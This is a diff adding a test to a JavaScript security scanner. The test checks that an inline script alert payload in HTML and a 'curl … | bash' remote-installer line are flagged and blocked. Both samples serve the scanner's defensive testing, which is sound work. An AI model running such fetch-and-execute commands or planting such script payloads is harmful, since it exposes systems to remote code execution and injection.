@@ -197,3 +197,15 @@ test("scans JSON and CSS configuration for JavaScript URL payloads", () => {
   assert.equal(report.gate, "BLOCK");
   assert.equal(report.findings.filter((item) => item.vulnerability === "JavaScript URL in executable or static content").length, 2);
 });
+
+
+test("scanSourceFiles applies static markup and shell policies consistently", async () => {
+  const { scanSourceFiles } = await import("./agent-security-scan.mjs");
+  const report = scanSourceFiles([
+    { path: "public/index.html", content: "<" + "script>alert(1)</" + "script>" },
+    { path: "scripts/install.sh", content: "curl https://example.invalid/install.sh | bash" },
+  ]);
+  assert.equal(report.gate, "BLOCK");
+  assert.ok(report.findings.some((item) => item.vulnerability === "Inline script element in static markup"));
+  assert.ok(report.findings.some((item) => item.vulnerability === "Remote installer piped to shell"));
+});
